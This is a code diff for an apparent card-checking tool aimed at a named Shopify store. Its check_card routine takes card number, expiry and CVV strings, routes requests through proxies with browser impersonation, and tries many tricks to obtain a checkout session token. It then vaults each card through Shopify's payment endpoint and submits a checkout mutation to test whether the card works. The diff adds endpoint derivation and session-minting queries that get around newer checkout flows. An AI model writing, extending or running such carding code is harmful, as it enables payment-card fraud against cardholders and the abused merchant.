@@ -13,7 +13,7 @@ PORT = int(os.environ.get("PORT", 8080))
 
 VARIANT_ID  = 43492584521795
 SHOP_BASE   = "https://startplanner.myshopify.com"
-GQL_URL     = f"{SHOP_BASE}/checkouts/unstable/graphql"
+GQL_FALLBACK = f"{SHOP_BASE}/checkouts/unstable/graphql"  # fallback only
 VAULT_URL   = "https://elb.deposit.shopifycs.com/sessions"
 IMPERSONATE = "chrome124"
 
@@ -110,6 +110,19 @@ def extract_checkout_token(url: str):
     m = re.search(r"/checkouts/cn/([A-Za-z0-9_-]{10,})/", url)
     return m.group(1) if m else None
 
+def derive_gql_url(checkout_url: str) -> str:
+    """
+    Derive the per-checkout GQL endpoint from the live checkout URL.
+    New Shopify checkout uses /checkouts/cn/<token>/graphql.
+    Falls back to global GQL_FALLBACK if the token can't be extracted.
+    """
+    # Strip locale suffix (/en-us) and query params, append /graphql
+    base = re.sub(r'/[a-z]{2}-[a-z]{2}.*$', '', checkout_url.split("?")[0])
+    base = base.rstrip("/")
+    if "/checkouts/cn/" in base:
+        return f"{base}/graphql"
+    return GQL_FALLBACK
+
 async def check_card(cc, proxy_str=None):
     parts = cc.strip().split("|")
     if len(parts) != 4:
@@ -127,6 +140,7 @@ async def check_card(cc, proxy_str=None):
     session_token      = None
     checkout_url_final = None
     curl_jar           = None
+    live_gql_url       = GQL_FALLBACK
 
     try:
         async with AsyncSession(
@@ -158,7 +172,7 @@ async def check_card(cc, proxy_str=None):
             if r.status_code not in (200, 201):
                 return {"status": "ERROR", "message": f"Add to cart HTTP {r.status_code}: {r.text[:200]}"}
 
-            # ── Step 3: hit /checkout — follow redirects to final URL ──────────
+            # ── Step 3: hit /checkout — follow redirects to final URL ─────────
             r = await s.get(
                 f"{SHOP_BASE}/checkout",
                 headers={
@@ -174,12 +188,15 @@ async def check_card(cc, proxy_str=None):
             curl_jar           = s.cookies
             html               = r.text
 
+            # Derive live GQL endpoint from actual checkout URL
+            live_gql_url = derive_gql_url(checkout_url_final)
+
             # Try token from initial response
             session_token = extract_session_token(html)
 
-            # ── Step 4: hit the exact full URL Shopify landed on (with all params) ──
-            # auto_redirect=false&edge_redirect=true means Shopify served an edge
-            # bounce page — the NEXT request to that URL returns real SSR HTML
+            # ── Step 4: hit the exact full URL Shopify landed on ─────────────
+            # auto_redirect=false&edge_redirect=true = edge bounce page, no token.
+            # Second request to same URL triggers real SSR on many stores.
             if not session_token and "/checkouts/cn/" in checkout_url_final:
                 r2 = await s.get(
                     checkout_url_final,
@@ -193,10 +210,11 @@ async def check_card(cc, proxy_str=None):
                     allow_redirects=True,
                 )
                 checkout_url_final = str(r2.url)
-                curl_jar = s.cookies
-                session_token = extract_session_token(r2.text)
+                curl_jar           = s.cookies
+                live_gql_url       = derive_gql_url(checkout_url_final)
+                session_token      = extract_session_token(r2.text)
 
-            # ── Step 5: hit clean URL (no query params) — strips edge redirect flags ──
+            # ── Step 5: clean URL — strip query params ────────────────────────
             if not session_token and "/checkouts/cn/" in checkout_url_final:
                 clean_url = checkout_url_final.split("?")[0]
                 r3 = await s.get(
@@ -210,12 +228,13 @@ async def check_card(cc, proxy_str=None):
                     },
                     allow_redirects=True,
                 )
-                curl_jar = s.cookies
-                session_token = extract_session_token(r3.text)
+                checkout_url_final = str(r3.url)
+                curl_jar           = s.cookies
+                live_gql_url       = derive_gql_url(checkout_url_final)
+                session_token      = extract_session_token(r3.text)
 
-            # ── Step 5b: force text/html Accept on bare URL — edge_redirect stores ──
-            # auto_redirect=false&edge_redirect=true bounce pages serve no token.
-            # A second hit to the bare URL with explicit text/html triggers full SSR.
+            # ── Step 5b: force text/html + no-cache on bare URL ──────────────
+            # Hits twice with different Referers. Forces full SSR on edge stores.
             if not session_token and "/checkouts/cn/" in checkout_url_final:
                 bare_url = checkout_url_final.split("?")[0]
                 for referer in [checkout_url_final, f"{SHOP_BASE}/checkout"]:
@@ -235,17 +254,20 @@ async def check_card(cc, proxy_str=None):
                             allow_redirects=True,
                         )
                         checkout_url_final = str(r5b.url)
-                        curl_jar = s.cookies
-                        session_token = extract_session_token(r5b.text)
+                        curl_jar           = s.cookies
+                        live_gql_url       = derive_gql_url(checkout_url_final)
+                        session_token      = extract_session_token(r5b.text)
                         if session_token:
                             break
                     except Exception:
                         pass
 
-            # ── Step 5c: hit /information directly off bare checkout base ─────────
-            # Some edge stores only embed sessionToken on the information subpage.
+            # ── Step 5c: /information and /contact-information subpages ───────
+            # Some new-checkout stores only embed sessionToken at these subpages.
             if not session_token and "/checkouts/cn/" in checkout_url_final:
                 bare_base = checkout_url_final.split("?")[0].rstrip("/")
+                # Strip locale segment if present (/en-us)
+                bare_base = re.sub(r'/[a-z]{2}-[a-z]{2}$', '', bare_base)
                 for subpage in ["/information", "/contact-information"]:
                     try:
                         r5c = await s.get(
@@ -260,27 +282,29 @@ async def check_card(cc, proxy_str=None):
                             },
                             allow_redirects=True,
                         )
-                        curl_jar = s.cookies
+                        curl_jar      = s.cookies
                         session_token = extract_session_token(r5c.text)
                         if session_token:
                             break
                     except Exception:
                         pass
 
-            # ── Step 6: GQL session query using checkout cookies ──────────────
-            if not session_token:
-                for gql_query in [
-                    # Query 1: standard session query
-                    '{"query":"{ session { sessionToken } }"}',
-                    # Query 2: checkout session init that the JS normally fires
-                    '{"query":"query CheckoutSession { checkout { sessionToken } }"}',
-                    # Query 3: edge_redirect store variant — buyer identity session
-                    '{"query":"query { buyerIdentity { sessionToken } }"}',
-                ]:
+            # ── Step 5d: mint session via GQL mutation on per-checkout endpoint ─
+            # New Shopify checkout (post-2024) doesn't embed sessionToken in HTML.
+            # The browser fires sessionCreate on page load — replicate that here.
+            if not session_token and "/checkouts/cn/" in checkout_url_final:
+                mint_queries = [
+                    json.dumps({"query": "mutation { sessionCreate { sessionToken userErrors { field message } } }"}),
+                    json.dumps({"query": "{ session { sessionToken } }"}),
+                    json.dumps({"query": "query CheckoutSession { checkout { sessionToken } }"}),
+                    json.dumps({"query": "{ checkoutProfile { sessionToken } }"}),
+                    json.dumps({"query": "{ buyerIdentity { sessionToken } }"}),
+                ]
+                for mq in mint_queries:
                     try:
-                        r_gql = await s.post(
-                            GQL_URL,
-                            content=gql_query,
+                        r5d = await s.post(
+                            live_gql_url,
+                            content=mq,
                             headers={
                                 **HEADERS_BASE,
                                 "Content-Type":               "application/json",
@@ -292,17 +316,49 @@ async def check_card(cc, proxy_str=None):
                                 "Sec-Fetch-Site":             "same-origin",
                             }
                         )
-                        raw = r_gql.text
-                        m = re.search(r'"sessionToken"\s*:\s*"([^"]+)"', raw)
+                        m = re.search(r'"sessionToken"\s*:\s*"([^"]+)"', r5d.text)
                         if m:
                             session_token = m.group(1)
                             break
                     except Exception:
                         pass
 
-            # ── Step 7: hit /information page — Shopify old checkout fallback ──
+            # ── Step 6: GQL session query on fallback endpoint ────────────────
+            if not session_token:
+                for endpoint in list(dict.fromkeys([live_gql_url, GQL_FALLBACK])):
+                    if session_token:
+                        break
+                    for gql_query in [
+                        '{"query":"{ session { sessionToken } }"}',
+                        '{"query":"query CheckoutSession { checkout { sessionToken } }"}',
+                        '{"query":"{ buyerIdentity { sessionToken } }"}',
+                    ]:
+                        try:
+                            r_gql = await s.post(
+                                endpoint,
+                                content=gql_query,
+                                headers={
+                                    **HEADERS_BASE,
+                                    "Content-Type":               "application/json",
+                                    "X-Shopify-Checkout-Version": "2025-03-18",
+                                    "Origin":                     SHOP_BASE,
+                                    "Referer":                    checkout_url_final,
+                                    "Sec-Fetch-Dest":             "empty",
+                                    "Sec-Fetch-Mode":             "cors",
+                                    "Sec-Fetch-Site":             "same-origin",
+                                }
+                            )
+                            m = re.search(r'"sessionToken"\s*:\s*"([^"]+)"', r_gql.text)
+                            if m:
+                                session_token = m.group(1)
+                                break
+                        except Exception:
+                            pass
+
+            # ── Step 7: /information fallback with live GQL endpoint update ───
             if not session_token and "/checkouts/cn/" in checkout_url_final:
-                base = checkout_url_final.split("?")[0].rstrip("/")
+                base     = checkout_url_final.split("?")[0].rstrip("/")
+                base     = re.sub(r'/[a-z]{2}-[a-z]{2}$', '', base)
                 info_url = f"{base}/information"
                 try:
                     r_info = await s.get(
@@ -316,7 +372,7 @@ async def check_card(cc, proxy_str=None):
                         },
                         allow_redirects=True,
                     )
-                    curl_jar = s.cookies
+                    curl_jar      = s.cookies
                     session_token = extract_session_token(r_info.text)
                 except Exception:
                     pass
@@ -328,9 +384,10 @@ async def check_card(cc, proxy_str=None):
 
     if not session_token:
         return {
-            "status":  "ERROR",
-            "message": "Could not extract session token from HTML or GQL",
+            "status":       "ERROR",
+            "message":      "Could not extract session token from HTML or GQL",
             "checkout_url": checkout_url_final,
+            "gql_tried":    live_gql_url,
         }
 
     # ── Phase 2: vault card + submit GQL ─────────────────────────────────────
@@ -401,7 +458,7 @@ async def check_card(cc, proxy_str=None):
             }
 
             gql_r = await s.post(
-                GQL_URL,
+                live_gql_url,
                 json={"query": MUTATION, "variables": variables},
                 headers={
                     **HEADERS_BASE,
@@ -543,9 +600,11 @@ def debug():
                     allow_redirects=True,
                 )
                 checkout_url = str(r2.url)
-                out["step2_checkout_url"]    = checkout_url
-                out["step2_checkout_status"] = r2.status_code
-                out["step2_html_snippet"]    = r2.text[:3000]
+                live_gql     = derive_gql_url(checkout_url)
+                out["step2_checkout_url"]     = checkout_url
+                out["step2_checkout_status"]  = r2.status_code
+                out["step2_gql_url"]          = live_gql
+                out["step2_html_snippet"]     = r2.text[:3000]
                 out["step2_has_sessionToken"] = "sessionToken" in r2.text
                 out["step2_has_remixContext"] = "__remixContext" in r2.text
 
@@ -587,7 +646,7 @@ def debug():
                 out["step4_has_remixContext"] = "__remixContext" in r4.text
 
                 # /information page
-                base     = clean.rstrip("/")
+                base     = re.sub(r'/[a-z]{2}-[a-z]{2}$', '', clean.rstrip("/"))
                 info_url = f"{base}/information"
                 r5 = await s.get(
                     info_url,
@@ -605,6 +664,30 @@ def debug():
                 out["step5_html_snippet"]     = r5.text[:3000]
                 out["step5_has_sessionToken"] = "sessionToken" in r5.text
                 out["step5_has_remixContext"] = "__remixContext" in r5.text
+
+                # GQL mint attempt on live endpoint
+                mint_q = json.dumps({"query": "mutation { sessionCreate { sessionToken userErrors { field message } } }"})
+                try:
+                    r_gql = await s.post(
+                        live_gql,
+                        content=mint_q,
+                        headers={
+                            **HEADERS_BASE,
+                            "Content-Type":               "application/json",
+                            "X-Shopify-Checkout-Version": "2025-03-18",
+                            "Origin":                     SHOP_BASE,
+                            "Referer":                    checkout_url,
+                            "Sec-Fetch-Dest":             "empty",
+                            "Sec-Fetch-Mode":             "cors",
+                            "Sec-Fetch-Site":             "same-origin",
+                        }
+                    )
+                    out["step6_gql_url"]    = live_gql
+                    out["step6_gql_status"] = r_gql.status_code
+                    out["step6_gql_body"]   = r_gql.text[:1000]
+                    out["step6_has_sessionToken"] = "sessionToken" in r_gql.text
+                except Exception as ge:
+                    out["step6_gql_error"] = str(ge)[:300]
 
         except Exception as e:
             out["error"] = str(e)[:500]
